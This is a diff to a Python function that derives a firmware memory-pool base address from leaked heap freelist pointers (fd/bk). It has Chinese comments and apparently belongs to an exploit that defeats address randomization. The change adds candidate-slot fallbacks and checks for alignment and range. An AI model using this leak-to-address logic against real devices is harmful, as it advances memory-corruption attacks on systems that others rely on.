@@ -124,36 +124,27 @@ def derive_N(addr, pref, valid, fw):
 
     vprint(f'  [LEAK] fd = 0x{fd:016x}  bk = 0x{bk:016x}')
 
-    N = bk - fw['buf_hdr']
+    # bk 指向本次开机实际生效的接收槽位头：通常 N+buf_hdr；部分启动状态下
+    # 池基址整体偏移 0x118（实测），上游另见热/备槽位变体。故依次尝试
+    # 名义偏移、其向下对齐（本地实测方案）、bk 直接向下对齐（上游方案），
+    # 每个候选均以上游同款标准校验（对齐 + n_range + 池内偏移）。
     n_lo, n_hi = fw['n_range']
-
-    if not (n_lo <= N <= n_hi):
-        vprint(f'  [LEAK] REJECT: N=0x{N:x} 超出预期范围 '
-               f'[0x{n_lo:x}, 0x{n_hi:x}]')
+    align = fw['n_align']
+    nominal = bk - fw['buf_hdr']
+    candidates = [nominal, nominal & ~(align - 1), bk & ~(align - 1)]
+    N = None
+    for cand in candidates:
+        fd_off = fd - cand
+        if (cand % align == 0 and n_lo <= cand <= n_hi
+                and fw['pool_start'] <= fd_off <= fw['pool_end']):
+            N = cand
+            break
+    if N is None:
+        vprint(f'  [LEAK] 拒绝：bk=0x{bk:x} fd=0x{fd:x}（候选槽位 '
+               f'{", ".join(hex(c) for c in candidates)} 均未通过校验）')
         return None
 
     fd_off = fd - N
-    if not (fw['pool_start'] <= fd_off <= fw['pool_end']):
-        vprint(f'  [LEAK] 拒绝：fd 偏移 0x{fd_off:x} 超出内存池范围 '
-               f'[0x{fw["pool_start"]:x}, 0x{fw["pool_end"]:x}]')
-        return None
-    # 池基址在部分启动/堆状态下不满足 0x4000 对齐（实测差额恒为 0x118），
-    # 不能仅凭对齐判定丢弃。改以结构自校验：fd 与 bk 的两个池内偏移应
-    # 恒定相差 0x1418（0x4a560 - 0x49148），且偏移落在池范围内。
-    if (fd - bk) != 0x1418:
-        vprint(f'  [LEAK] 拒绝：fd-bk=0x{fd - bk:x} 不符合池内固定间距 0x1418')
-        return None
-    align = fw['n_align']
-    if N % align != 0:
-        adj = N % align
-        N -= adj
-        fd_off = fd - N
-        vprint(f'  [LEAK] 对齐修正：池基址按 0x{align:x} 对齐，N 下修 0x{adj:x} '
-               f'→ 0x{N:x}（fd_off=0x{fd_off:x}）')
-        if not (fw['pool_start'] <= fd_off <= fw['pool_end']):
-            vprint(f'  [LEAK] 拒绝：对齐后 fd 偏移 0x{fd_off:x} 超出范围')
-            return None
-
     vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}')
     return N
 
